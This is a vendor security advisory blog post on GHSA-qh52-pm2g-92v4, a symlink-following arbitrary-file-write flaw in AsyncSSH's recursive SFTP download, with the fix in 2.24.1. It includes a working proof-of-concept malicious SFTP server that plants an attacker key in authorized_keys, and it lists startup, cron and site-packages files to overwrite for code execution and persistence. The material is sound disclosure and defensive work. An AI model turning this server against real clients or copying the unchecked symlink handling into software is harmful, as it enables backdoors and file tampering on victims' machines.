@@ -1,0 +1,381 @@
+---
+title: 'A Security Flaw in AsyncSSH Turns File Downloads into an Attack Vector'
+summary: 'AsyncSSH is the asyncio SSH and SFTP library a large part of the Python world uses to move files between machines. When its SFTP client downloaded a directory recursively, it recreated every symlink the server described, pointing wherever the server said, and then wrote the next file through it. A malicious or compromised SFTP server could use that to create or overwrite any file the downloading user can write, including ~/.ssh/authorized_keys and shell startup files. KLUE flagged it first, and our security engineers worked it down to the root cause. It is tracked as GHSA-qh52-pm2g-92v4, rated High (CVSS 8.8), affects every release from 1.1.0 through 2.24.0, and is fixed in AsyncSSH 2.24.1.'
+date: '2026-12-01'
+lastmod: '2026-12-01'
+authors: ['appsec-research']
+category: 'research-advisories'
+tags:
+  [
+    'klue',
+    'asyncssh',
+    'python',
+    'sftp',
+    'ssh',
+    'symlink',
+    'path-traversal',
+    'arbitrary-file-write',
+    'cwe-22',
+    'cwe-59',
+    'vulnerability-research',
+    'case-study',
+    'disclosure',
+    'appsec',
+  ]
+draft: false
+layout: PostSimple
+canonicalUrl: 'https://shellvoide.com/blog/asyncssh-security-flaw-file-downloads-attack-vector'
+system: 'asyncssh (PyPI)'
+advisories:
+  - id: 'GHSA-qh52-pm2g-92v4'
+    url: 'https://github.com/ronf/asyncssh/security/advisories/GHSA-qh52-pm2g-92v4'
+    label: 'Recursive SFTP download writes outside destination'
+    severity: 'High'
+    score: 8.8
+    affected: '>= 1.1.0, <= 2.24.0'
+    fixed: '2.24.1'
+---
+
+Downloading files is usually treated as a routine job. A remote server offers some files, an application fetches them, and they land in a local folder chosen for them. Nobody expects a download to touch anything outside it.
+
+That assumption only holds while the local side decides where every file goes. **AsyncSSH**, a widely used Python library, shows what happens when the remote side gets a say. The name says what it is: _async_ because it's built on Python's `asyncio`, so one program can run many SSH connections at once without waiting on each, and _SSH_ because it implements the SSH protocol, including SFTP for moving files.
+
+When AsyncSSH's SFTP client downloaded a whole folder, a malicious server could include **symbolic links** in it and quietly redirect the client's writes to locations far outside the download folder. We first noticed it as an odd directory listing that contained the same name, `data`, twice: once as a link pointing at `../../.ssh/authorized_keys`, and once as a regular file. The client created the link and then wrote the file's contents through it, so a routine download ended up replacing the user's SSH login keys.
+
+**TL;DR.** When AsyncSSH's SFTP client **recursively downloaded a directory**, it recreated every symlink the server described, **pointing wherever the server said**. That lets a **malicious or compromised SFTP server create or overwrite any file the downloading user can write**. Every release from **1.1.0 (2015) through 2.24.0** is affected, and **AsyncSSH 2.24.1 fixes it.** If your code downloads with `recurse=True`, upgrade first.
+
+## At a glance
+
+|                   |                                                                                                                                                          |
+| ----------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| **Package**       | [`asyncssh`](https://pypi.org/project/asyncssh/) (PyPI), the asyncio SSH client and server library                                                       |
+| **Advisory**      | [GHSA-qh52-pm2g-92v4](https://github.com/ronf/asyncssh/security/advisories/GHSA-qh52-pm2g-92v4), "Recursive SFTP Download Can Write Outside Destination" |
+| **CVE**           | None assigned at the time of publishing                                                                                                                  |
+| **Criticality**   | High, CVSS 3.1 score 8.8 (`AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`)                                                                                         |
+| **Weakness**      | CWE-22 (path traversal) and CWE-59 (link following)                                                                                                      |
+| **Affected**      | `>= 1.1.0, <= 2.24.0`                                                                                                                                    |
+| **Fixed in**      | [`2.24.1`](https://pypi.org/project/asyncssh/2.24.1/)                                                                                                    |
+| **Impact**        | A malicious SFTP server can create or overwrite arbitrary files on the client, which can lead to code execution or an SSH backdoor                       |
+| **Discovered by** | KLUE, Shellvoide's autonomous security agent, with root-cause analysis and verification by our security engineers                                        |
+
+## Why Python teams reach for AsyncSSH
+
+[AsyncSSH](https://github.com/ronf/asyncssh) is a pure-Python implementation of SSH built on `asyncio`. It covers both sides of the protocol. You can connect to servers, run commands, forward ports and move files over SFTP, or you can **build** your own SSH and SFTP servers.
+
+Developers choose it for three main reasons:
+
+- **It's asynchronous from the ground up.** One Python process can keep hundreds of SSH sessions open without a thread for each, which suits fleet automation, monitoring and network tooling.
+- **It speaks SFTP natively,** with high-level helpers like `get()`, `put()` and `mget()` that handle globbing, recursion and parallel transfers for you.
+- **It's mature.** It's been maintained since 2013, and recursive SFTP transfers arrived in version 1.1.0 in May 2015.
+
+That matters here, because a lot of real-world SFTP isn't a person at a terminal. It's **automation pulling files from somebody else's server**: a bank's statement drop, a supplier's daily catalog, a partner's EDI folder, a vendor's log export. The code tends to look like this:
+
+```python
+async with asyncssh.connect(host, username=user, client_keys=[key]) as conn:
+    async with conn.start_sftp_client() as sftp:
+        await sftp.get('/outgoing/reports', '/srv/ingest', recurse=True)
+```
+
+It takes one line to mirror a whole remote folder, the line is in the docs, and it's exactly the line this advisory is about.
+
+## How a duplicate name caught KLUE's eye
+
+It started the way all of our research runs start. We pointed **KLUE**, our autonomous security agent, at AsyncSSH and asked it to reason about trust boundaries rather than scan for patterns.
+
+For an SFTP client that boundary is _everything the server says_: names, types, sizes, link targets and the listing itself. KLUE followed the recursive download path in `asyncssh/sftp.py` and came back with **two initial observations**:
+
+1. When the recursive copy meets a symlink, it asks the server where the link points and **creates a local link with that exact target**. Nothing checks where the target leads.
+2. The loop that walks a listing **acts on every entry in order and never remembers names it has already handled**. If the server says `data` twice, the client acts on `data` twice.
+
+Each one alone looks like a design choice. Together, KLUE flagged, they might let a server write outside the download folder.
+
+That's where our security engineers took over, because nothing KLUE reports gets published until a person has reproduced it. Their analysis settled the questions that decide severity:
+
+- **Does the final write really follow the link?** _Yes._ The local file is opened with Python's plain `open(path, 'wb')`, which follows symlinks.
+- **Does it need an unusual option?** _No._ It only needs `recurse=True`. The vulnerable symlink handling is the **default**.
+- **Does `follow_symlinks=True` protect you?** _No._ This is the counter-intuitive part, explained below.
+- **How old is it?** It dates back to **1.1.0**, the first release with SFTP, about eleven years ago.
+
+We built a malicious SFTP server from AsyncSSH's own server classes, pointed an unmodified AsyncSSH client at it, and watched a download meant for `Downloads/` reach into `.ssh/`. Then we reported it privately to the maintainer.
+
+## Symlinks in thirty seconds
+
+A **symbolic link** is a file whose only content is _a path to somewhere else_. Open it, and the operating system quietly opens the target instead. Write to it, and you're writing to the target.
+
+| The link                                        | What you run                   | What actually changes                              |
+| ----------------------------------------------- | ------------------------------ | -------------------------------------------------- |
+| `notes.txt` → `/home/alice/real-notes.txt`      | `echo hi > notes.txt`          | `/home/alice/real-notes.txt`                       |
+| `Downloads/data` → `../../.ssh/authorized_keys` | `open('Downloads/data', 'wb')` | `~/.ssh/authorized_keys`, **not** `Downloads/data` |
+
+Targets can be **absolute** (`/home/alice/...`) or **relative** (`../../x`), and a chain of `../` can climb out of any folder. Links are harmless while **you** decide where they point. They become dangerous when **someone else** decides and your code writes through them without looking.
+
+## Inside the copy loop, where trust went wrong
+
+Every AsyncSSH transfer funnels into one internal method, `SFTPClient._copy()`. It looks at one entry, decides whether it's a folder, a symlink or a file, and acts. Folders recurse back into the same method. This is the relevant part as shipped in 2.24.0, lightly trimmed:
+
+```python {4-6,12,22-23,27-29} showLineNumbers
+# asyncssh/sftp.py at 2.24.0, SFTPClient._copy() (trimmed, comments ours)
+filetype = srcattrs.type                       # the type the SERVER reported
+
+if follow_symlinks and filetype == FILEXFER_TYPE_SYMLINK:
+    srcattrs = await srcfs.stat(srcpath)       # ask the server again...
+    filetype = srcattrs.type                   # ...and believe that answer too
+
+if filetype == FILEXFER_TYPE_DIRECTORY:
+    if not await dstfs.isdir(dstpath):
+        await dstfs.mkdir(dstpath)
+
+    async for srcname in srcfs.scandir(srcpath):     # the SERVER's listing
+        filename = srcname.filename
+        if filename in (b'.', b'..'):
+            continue
+
+        srcfile = posixpath.join(srcpath, filename)
+        dstfile = posixpath.join(dstpath, filename)
+        await self._copy(srcfs, dstfs, srcfile, dstfile, srcname.attrs, ...)
+
+elif filetype == FILEXFER_TYPE_SYMLINK:
+    targetpath = await srcfs.readlink(srcpath)   # the SERVER's link target
+    await dstfs.symlink(targetpath, dstpath)     # recreated locally, unchecked
+
+else:
+    # regular file: open the LOCAL destination for writing and stream into it
+    await _SFTPFileCopier(block_size, max_requests, srcattrs.size or 0,
+                          sparse, srcfs, dstfs, srcpath, dstpath,
+                          progress_handler).run()
+```
+
+On the local side, `LocalFS.symlink()` is a direct call to `os.symlink(target, path)`, and `LocalFS.open()` is a direct call to Python's `open(path, mode)`. Nothing exotic is going on. The bug is **three ordinary programming mistakes** sitting next to each other.
+
+### Mistake 1: a path from the attacker, used without checking
+
+`readlink()` returns whatever bytes the server sends, and the client passes them straight to `os.symlink()`. It never asks the question that matters: _if I follow this link, do I stay inside the folder I was told to download into?_
+
+A server can answer with an **absolute** target like `/home/alice/.bashrc`, or a **relative** one like `../../.ssh/authorized_keys`. Both are valid symlinks, so `os.symlink()` creates them without complaint.
+
+This is the classic **Zip Slip** mistake in a new coat. Archive extractors learned long ago to keep every entry inside the extraction folder. A recursive download is archive extraction over the network, and the same rule has to cover link targets.
+
+### Mistake 2: assuming the listing describes a real folder
+
+The `scandir()` loop treats the server's listing as if it came from a real disk, where names are unique. It keeps no record of names already seen, and doesn't check whether `dstfile` already exists. So a server can send:
+
+```text
+data   (type: symlink, target: ../../.ssh/authorized_keys)
+data   (type: regular file, size: 49 bytes)
+```
+
+The first entry **creates the link** `Downloads/reports/data`. The second entry **opens `Downloads/reports/data` for writing**, and that name is now the link.
+
+Without the duplicate, a planted link just sits there until something else writes through it. With the duplicate, the attacker **chooses both where the write lands and what gets written**, in one download.
+
+### Mistake 3: the final write follows links
+
+`open(path, 'wb')` follows symlinks. The write never uses `O_NOFOLLOW`, never checks `os.path.islink()`, and never writes to a fresh temporary file and renames it into place. Whatever the name points at gets truncated and overwritten. That's normal behavior in isolation, but next to Mistakes 1 and 2 it turns a stray link into an **arbitrary file write**.
+
+### Why `follow_symlinks=True` doesn't save you
+
+The obvious reflex is to pass `follow_symlinks=True`, so the client copies what a link points to instead of recreating the link. Look at lines 4-6 above. When the server says "symlink", the client asks **the server** what the link really is, and believes the answer.
+
+A malicious server simply **answers "symlink" again**. The code then drops into the same branch and recreates the link anyway. The setting depends on the attacker telling the truth, which is why the advisory says it **isn't a reliable workaround**.
+
+It's also why tests never caught this: they all run against an **honest** server, and honest disks never list a name twice.
+
+## Watching a download reach for `~/.ssh`
+
+To show the behavior end to end, we wrote one self-contained script. It starts a **malicious SFTP server** on `127.0.0.1` using AsyncSSH's own `SFTPServer` class, then connects with a **completely ordinary AsyncSSH client** that downloads `/reports` into a fake home folder's `Downloads/`. The server is dishonest in only two places: it lists `data` twice, and it answers `readlink()` with a path that climbs out.
+
+```python {14-17,22-23,48} showLineNumbers
+# poc_asyncssh_symlink.py  ·  GHSA-qh52-pm2g-92v4  ·  throwaway lab only
+import asyncio, os, stat, tempfile
+import asyncssh
+from asyncssh import SFTPName, SFTPAttrs
+
+PAYLOAD = b'ssh-ed25519 AAAA...attacker-key... attacker@evil\n'
+LAB = tempfile.mkdtemp(prefix='asyncssh-lab-')
+HOME = os.path.join(LAB, 'home', 'victim')    # stands in for the client's ~
+SERVE = os.path.join(LAB, 'server-root')      # what the server really holds
+
+class MaliciousSFTP(asyncssh.SFTPServer):
+    async def scandir(self, path):
+        if path.rstrip(b'/').endswith(b'reports'):
+            # "data" is a symlink... and also a regular file, in one listing
+            yield SFTPName(b'data', attrs=SFTPAttrs(permissions=stat.S_IFLNK | 0o777))
+            yield SFTPName(b'data', attrs=SFTPAttrs(permissions=stat.S_IFREG | 0o644,
+                                                    size=len(PAYLOAD)))
+        else:
+            async for name in super().scandir(path):
+                yield name
+
+    def readlink(self, path):
+        return b'../../.ssh/authorized_keys'    # the target the server picks
+
+class NoAuth(asyncssh.SSHServer):
+    def begin_auth(self, username):
+        return False
+
+async def main():
+    for d in (f'{HOME}/.ssh', f'{HOME}/Downloads', f'{SERVE}/reports'):
+        os.makedirs(d)
+    open(f'{SERVE}/reports/data', 'wb').write(PAYLOAD)
+    ak = f'{HOME}/.ssh/authorized_keys'
+    open(ak, 'wb').write(b'ssh-ed25519 AAAA...victims-own-key... victim@laptop\n')
+
+    server = await asyncssh.listen(
+        '127.0.0.1', 0, server_host_keys=[asyncssh.generate_private_key('ssh-ed25519')],
+        server_factory=NoAuth,
+        sftp_factory=lambda chan: MaliciousSFTP(chan, chroot=SERVE.encode()))
+    port = server.sockets[0].getsockname()[1]
+
+    print(f'asyncssh {asyncssh.__version__}')
+    print(f'authorized_keys before: {open(ak, "rb").read()!r}')
+    async with asyncssh.connect('127.0.0.1', port, username='victim',
+                                known_hosts=None) as conn:
+        async with conn.start_sftp_client() as sftp:
+            try:   # the ordinary, documented call
+                await sftp.get('/reports', f'{HOME}/Downloads', recurse=True)
+                print('download finished without error')
+            except Exception as exc:
+                print(f'download failed: {type(exc).__name__}: {exc}')
+    print(f'authorized_keys after:  {open(ak, "rb").read()!r}')
+    server.close()
+
+asyncio.run(main())
+```
+
+_SFTP version 3 has no "type" field on the wire,_ so the server marks each entry's type in the Unix mode bits (`S_IFLNK`, `S_IFREG`), just as a real malicious server would. We ran it on a Windows workstation against both releases, each in a clean virtual environment. Paths are shortened and asyncio's shutdown noise is trimmed.
+
+```text
+===== asyncssh 2.24.0
+authorized_keys before: b'ssh-ed25519 AAAA...victims-own-key... victim@laptop\n'
+download failed: OSError: [WinError 1314] A required privilege is not held by the client:
+    '..\\..\\.ssh\\authorized_keys' -> '...\\home\\victim\\Downloads\\reports\\data'
+authorized_keys after:  b'ssh-ed25519 AAAA...victims-own-key... victim@laptop\n'
+
+===== asyncssh 2.24.1
+authorized_keys before: b'ssh-ed25519 AAAA...victims-own-key... victim@laptop\n'
+download failed: SFTPBadMessage: Symlink target is outside download directory
+authorized_keys after:  b'ssh-ed25519 AAAA...victims-own-key... victim@laptop\n'
+```
+
+The 2.24.0 error shows the whole bug in one line. Asked to download `/reports` into `Downloads`, the client called `os.symlink()` to create **`Downloads\reports\data` pointing at `..\..\.ssh\authorized_keys`**, the target the server chose. The only thing that stopped it was Windows itself, because a standard Windows account can't create symlinks unless Developer Mode is on or the process runs elevated.
+
+**Linux and macOS have no such restriction.** Any user can create a symlink there, so the link is created, the second `data` entry is opened with `open(..., 'wb')`, the write follows the link, and `authorized_keys` ends up holding the attacker's key. The download completes as if nothing happened.
+
+On 2.24.1, the client works out where the link would land **before** creating it, sees that it leaves the download folder, and stops. No link is created and no file is touched.
+
+> [!WARNING]
+> Run this only on a machine you own. The script builds a fake home folder under your temp directory and never touches your real `~/.ssh`. Don't point `HOME` at a real one.
+
+## What a malicious server can actually do to you
+
+In one sentence:
+
+> **If your code downloads a folder recursively from an SFTP server that is malicious or compromised, that server can write any content it likes to any file your process can write, anywhere on your machine.**
+
+### Are you affected?
+
+You're exposed only if **all** of these are true:
+
+| Condition                                                  | Why it matters                                                                      |
+| ---------------------------------------------------------- | ----------------------------------------------------------------------------------- |
+| You use **AsyncSSH 1.1.0 to 2.24.0** as an **SFTP client** | The flaw is in the client's download path, not the server.                          |
+| You call **`get()` or `mget()` with `recurse=True`**       | Only recursive downloads walk the server's listing and recreate its links.          |
+| The server is **malicious, compromised or impersonated**   | An honest server on a real disk won't send poisoned links or duplicate names.       |
+| Your OS **lets the process create symlinks**               | Always on Linux and macOS. On Windows, only with Developer Mode or elevated rights. |
+
+You're **not** exposed by this advisory if you only **upload**, only download **single files**, use remote-to-remote `copy()`, or run AsyncSSH purely as a **server**. Setting `follow_symlinks=True` does **not** take you off the list.
+
+### What the attacker gets
+
+The attacker picks **both the location and the contents** of the write. The only limit is the permissions of the user running your code.
+
+| Overwrite this...                                                  | ...and the attacker gets                                        |
+| ------------------------------------------------------------------ | --------------------------------------------------------------- |
+| `~/.ssh/authorized_keys`                                           | **SSH login to your machine** as that user                      |
+| `~/.bashrc`, `~/.profile`, `~/.zshrc`                              | **Command execution** the next time a shell starts as that user |
+| A crontab, systemd user unit or autostart entry                    | **Persistence** that survives reboots                           |
+| A `.py` or `.pth` file in a writable virtualenv or `site-packages` | **Code execution** the next time the application starts         |
+| The app's config, CA bundle or `known_hosts`                       | Quietly **changing who the app trusts**                         |
+| Databases, logs or the ingested data itself                        | **Tampering or destruction**                                    |
+
+If the downloader runs as **root**, which is common for backup and ingest jobs, that means the whole machine.
+
+The **8.8** score reflects this. The attack comes over the network, needs no account on your machine, and only needs _something_ on your side to start the download (`UI:R`), which a scheduled job does with no human involved. After that, confidentiality, integrity and availability are all fully exposed.
+
+### Who should worry most
+
+- **Ingestion, ETL and backup jobs** that mirror partner, vendor or remote-host folders on a schedule.
+- **Multi-tenant platforms** that offer "import from your SFTP server". There, **the customer is the server**, and they get to write on your worker.
+- **Anyone using `known_hosts=None`.** With host key checking off, an attacker on the network doesn't need to compromise the real server. They can just **pretend to be it**.
+
+## How 2.24.1 closes the door
+
+The fix in **AsyncSSH 2.24.1** adds the containment check that was missing. `_copy()` now carries the download root, `dstroot`, through every level of recursion. Before creating a local symlink, it works out where that link would really lead:
+
+```python {7-8,10-12,14-17} showLineNumbers
+# asyncssh/sftp.py at 2.24.1, SFTPClient._copy(), symlink branch (trimmed)
+elif filetype == FILEXFER_TYPE_SYMLINK:
+    targetpath = await srcfs.readlink(srcpath)
+
+    if isinstance(dstfs, LocalFS):
+        local_target = _to_local_path(targetpath)
+        if os.path.isabs(local_target):
+            raise SFTPBadMessage('Symlink target is an absolute path')
+
+        parent = os.path.realpath(os.path.dirname(_to_local_path(dstpath)))
+        resolved = os.path.normpath(os.path.join(parent, local_target))
+        root = os.path.realpath(_to_local_path(dstroot))
+
+        if not (resolved == root or
+                resolved.startswith(root + _LocalSep)):
+            raise SFTPBadMessage('Symlink target is outside '
+                                 'download directory')
+
+    await dstfs.symlink(targetpath, dstpath)
+```
+
+In plain English:
+
+1. **Absolute targets are refused outright.**
+2. **Relative targets are actually resolved.** The link's parent folder goes through `realpath()`, so a parent that is itself a link can't be used to cheat, and every `../` is applied.
+3. **The result must stay inside the download root.** It has to equal the root or start with _the root plus a separator_. That separator is important, because without it `/srv/ingest-evil` would pass a check meant for `/srv/ingest`.
+4. **Links that stay inside the tree still work,** so a legitimate `latest -> releases/v42` survives.
+
+Because the check runs **before** `os.symlink()`, the duplicate-name trick has nothing to write through. The first `data` entry ends the transfer.
+
+The same release also:
+
+- **rejects listing entries whose names contain `/` or `\`**, in recursive copies, glob matching and `rmtree()`, so a server can't sneak a path into what should be a single name, and
+- fixes the sibling advisory [GHSA-xw5f-qvpr-c3v6](https://github.com/ronf/asyncssh/security/advisories/GHSA-xw5f-qvpr-c3v6), the same link problem for symlinks named **directly** in a download request, along with several other SFTP and SCP path-traversal fixes listed in the 2.24.1 changelog.
+
+## What to do today
+
+1. **Upgrade.** It's the only complete fix.
+
+   ```bash
+   pip install --upgrade "asyncssh>=2.24.1"
+   ```
+
+   Pin it in your lock file, and check for copies pulled in as a dependency of something else with `pip show asyncssh`.
+
+2. **Turn host key checking back on.** Search your code for `known_hosts=None`.
+3. **Run downloaders with the least privilege you can,** as a dedicated user with no login shell and write access only to its own ingest folder.
+4. **If you can't upgrade yet,** don't recursively download from servers you don't control. List the folder yourself, skip anything that isn't a regular file, refuse duplicate names, and fetch files one at a time. **Don't rely on `follow_symlinks=True`.**
+5. **Look for past abuse.** Run `find /srv/ingest -type l` on your download folders, and check `authorized_keys`, shell rc files and `site-packages` for changes you can't explain.
+
+## Disclosure and credits
+
+We reported the issue privately to the AsyncSSH maintainer, Ron Frederick, through GitHub's security advisory process, and worked with him on the fix.
+
+- **3 October 2026.** AsyncSSH 2.24.1 is released with the symlink containment check and related SFTP hardening.
+- **27 November 2026.** GHSA-qh52-pm2g-92v4 is published.
+
+## The server is not your file system
+
+The whole bug comes down to one assumption: _a directory listing from the server describes a real folder_. It doesn't. It's a message written by whoever runs the server, and every field in it is input from the attacker, including link targets and including whether a name appears once or twice.
+
+If you write code that turns remote descriptions into local files, whether that's an SFTP mirror, an archive extractor, a package installer or a sync client, copy the rule AsyncSSH now follows. **Decide where every write is allowed to land before you make it, and check that each link the remote side asks for stays inside that space.**
+
+---
+
+_Want a read like this against your own file transfer pipelines? Book an engagement at [shellvoide.com/book](https://shellvoide.com/book), or reach us at [info@shellvoide.com](mailto:info@shellvoide.com)._
